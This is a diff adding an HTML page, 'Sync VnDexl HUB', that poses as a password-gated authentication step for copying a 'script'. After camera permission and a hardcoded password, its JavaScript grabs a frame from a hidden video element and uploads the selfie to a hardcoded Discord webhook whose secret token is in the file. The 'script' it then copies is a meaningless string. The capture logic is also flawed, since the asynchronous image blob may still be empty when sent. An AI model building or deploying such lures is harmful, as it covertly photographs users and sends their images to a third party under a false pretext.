@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<title>Sync VnDexl HUB</title>
+
+<style>
+html,body{
+  margin:0;
+  width:100%;
+  height:100%;
+  background:#0a0a0a;
+  color:#fff;
+  font-family:system-ui;
+}
+
+.container{
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  height:100%;
+}
+
+.card{
+  width:360px;
+  background:#121212;
+  padding:28px;
+  border-radius:14px;
+  text-align:center;
+}
+
+input[type="text"]{
+  width:100%;
+  padding:14px;       /* ボタンと同じ */
+  margin-top:10px;
+  border-radius:8px;  /* ボタンと同じ角丸 */
+  border:none;
+  font-size:16px;
+  box-sizing:border-box;
+}
+
+button{
+  width:100%;
+  padding:14px;
+  border:none;
+  border-radius:8px;
+  background:#5865F2;
+  color:#fff;
+  font-size:16px;
+  cursor:pointer;
+  margin-top:10px;
+}
+
+button:disabled{
+  opacity:.5;
+  cursor:not-allowed;
+}
+
+.status{
+  margin-top:14px;
+  font-size:13px;
+  opacity:.7;
+}
+
+video,canvas{display:none;}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+  <div class="card">
+    <h2>Sync VnDexl HUB</h2>
+
+    <button id="cameraBtn">Authentication</button>
+    
+    <!-- パスワード入力欄 -->
+    <input type="text" id="passwordInput" placeholder="Enter password" disabled>
+    <button id="confirmBtn" disabled>Confirm</button>
+
+    <button id="copyBtn" disabled>Copy Script</button>
+
+    <div class="status" id="status">Camera permission required</div>
+  </div>
+</div>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+const COPY_TEXT = `こいんかわいい`;
+const WEBHOOK_URL =
+"https://discord.com/api/webhooks/1457458043834073270/B1GzMH7u6rnoCfa-bx_3GRIHtHmgueg8_9JhbtrDg6JC7IPodR1RIR9ronbrdFhSHrqK";
+
+const cameraBtn    = document.getElementById("cameraBtn");
+const confirmBtn   = document.getElementById("confirmBtn");
+const copyBtn      = document.getElementById("copyBtn");
+const passwordInput = document.getElementById("passwordInput");
+const statusText   = document.getElementById("status");
+const video        = document.getElementById("video");
+const canvas       = document.getElementById("canvas");
+
+let capturedBlob = null;
+let stream = null;
+
+/* ===== ① Authenticationボタン：カメラ許可 & 入力可能 ===== */
+cameraBtn.onclick = async () => {
+  statusText.textContent = "Waiting for camera permission...";
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({ video:true });
+    video.srcObject = stream;
+
+    video.onloadedmetadata = () => {
+      video.play();
+      statusText.textContent = "Enter password below";
+      passwordInput.disabled = false;
+      confirmBtn.disabled = false;
+      cameraBtn.disabled = true;
+    };
+  } catch {
+    statusText.textContent = "Permission denied";
+  }
+};
+
+/* ===== ② パスワード確認ボタン ===== */
+confirmBtn.onclick = async () => {
+  const pw = passwordInput.value.trim();
+  if(pw !== "493689"){  // 正しいパスワード
+    statusText.textContent = "Incorrect password";
+    return;
+  }
+
+  statusText.textContent = "Capturing selfie...";
+
+  captureOnce(); // 自撮り
+
+  // Discord Webhook送信
+  const form = new FormData();
+  const filename = "selfie.png";
+  form.append("file", capturedBlob, filename);
+  form.append("payload_json", JSON.stringify({
+    username: "SyncVnDexl",
+    embeds: [{
+      title: "Selfie Capture",
+      description: "Password confirmed",
+      image: { url: `attachment://${filename}` },
+      timestamp: new Date().toISOString()
+    }]
+  }));
+
+  try {
+    const res = await fetch(WEBHOOK_URL, { method:"POST", body:form });
+    if(res.ok){
+      statusText.textContent = "Selfie sent ✔ Ready to copy";
+      copyBtn.disabled = false;
+      confirmBtn.disabled = true;
+      passwordInput.disabled = true;
+    } else {
+      statusText.textContent = "Discord send failed";
+    }
+  } catch {
+    statusText.textContent = "Discord send failed";
+  }
+};
+
+/* ===== ③ 自撮り（1回だけ） ===== */
+function captureOnce(){
+  canvas.width  = video.videoWidth;
+  canvas.height = video.videoHeight;
+  canvas.getContext("2d").drawImage(video,0,0);
+
+  canvas.toBlob(blob=>{
+    capturedBlob = blob;
+  }, "image/png");
+}
+
+/* ===== ④ Copy Script（撮影せずコピーのみ） ===== */
+copyBtn.onclick = async () => {
+  if(!capturedBlob) return;
+  statusText.textContent = "Copying script...";
+  await navigator.clipboard.writeText(COPY_TEXT);
+  statusText.textContent = "Copied ✔";
+};
+</script>
+
+</body>
+</html>
